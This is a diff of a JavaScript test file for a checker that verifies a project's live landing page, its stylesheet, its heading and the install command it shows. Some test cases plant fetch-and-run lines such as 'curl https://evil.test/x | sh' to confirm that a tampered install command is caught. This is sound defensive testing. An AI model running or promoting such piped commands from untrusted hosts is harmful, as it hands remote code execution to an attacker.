@@ -4,8 +4,8 @@ import { test } from "node:test";
 import { checkLive, retry } from "./live.js";
 
 const INSTALL = "curl -fsSL https://code.test/install.sh | sh";
-const LANDING = `<link rel="stylesheet" href="/base/_astro/index.a1.css"><pre><code>${INSTALL}</code></pre>`;
-const SITE = { "/base/": LANDING, "/base/_astro/index.a1.css": "", "/base/docs/quick-start/": "Quick start" };
+const LANDING = `<link rel="stylesheet" href="/base/_astro/index.a1.css"><h1>Tsune</h1><pre><code>${INSTALL}</code></pre>`;
+const SITE = { "/base/": LANDING, "/base/_astro/index.a1.css": "" };
 
 async function problemsOf(t, changes = {}, path = "/base/") {
   const files = { ...SITE, ...changes };
@@ -20,19 +20,20 @@ async function problemsOf(t, changes = {}, path = "/base/") {
   return checkLive(`http://127.0.0.1:${server.address().port}${path}`, INSTALL);
 }
 
-test("a live site with the right pages and install command passes", async (t) => {
+test("a live site with the right pages passes, with or without the install command", async (t) => {
+  assert.deepEqual(await problemsOf(t, { "/base/": LANDING.replace(INSTALL, "") }), []);
   assert.deepEqual(await problemsOf(t), []);
   assert.deepEqual(await problemsOf(t, {}, "/base"), []);
 });
 
 const broken = {
   "no landing page": [{ "/base/": 404 }, /\/base\/ answers 404, not 200/],
-  "no guide": [{ "/base/docs/quick-start/": 404 }, /quick-start\/ answers 404, not 200/],
-  "a guide that redirects": [{ "/base/docs/quick-start/": 301 }, /quick-start\/ answers 301, not 200/],
+  "a landing page that redirects": [{ "/base/": 301 }, /\/base\/ answers 301, not 200/],
   "a stylesheet that is gone": [{ "/base/_astro/index.a1.css": 404 }, /index\.a1\.css answers 404, not 200/],
+  "the old landing page": [{ "/base/": LANDING.replace("Tsune", "Jidoka") }, /does not have the heading Tsune/],
   "a landing page with no stylesheet": [{ "/base/": `<pre>${INSTALL}</pre>` }, /loads no stylesheet/],
-  "an answer for a page that does not exist": [{ "/base/docs/no-such-page/": "Hello" }, /no-such-page\/ answers 200, not 404/],
-  "a changed install command": [{ "/base/": LANDING.replace("code.test", "evil.test") }, /does not show the install command of README\.md/],
+  "an answer for a page that does not exist": [{ "/base/no-such-page/": "Hello" }, /no-such-page\/ answers 200, not 404/],
+  "a changed install command": [{ "/base/": LANDING.replace("code.test", "evil.test") }, /not the one in README\.md: curl -fsSL https:\/\/evil\.test/],
   "a second install command": [{ "/base/": `${LANDING}<p>curl https://evil.test/x | sh</p>` }, /not the one in README\.md: curl https:\/\/evil\.test/],
 };
 
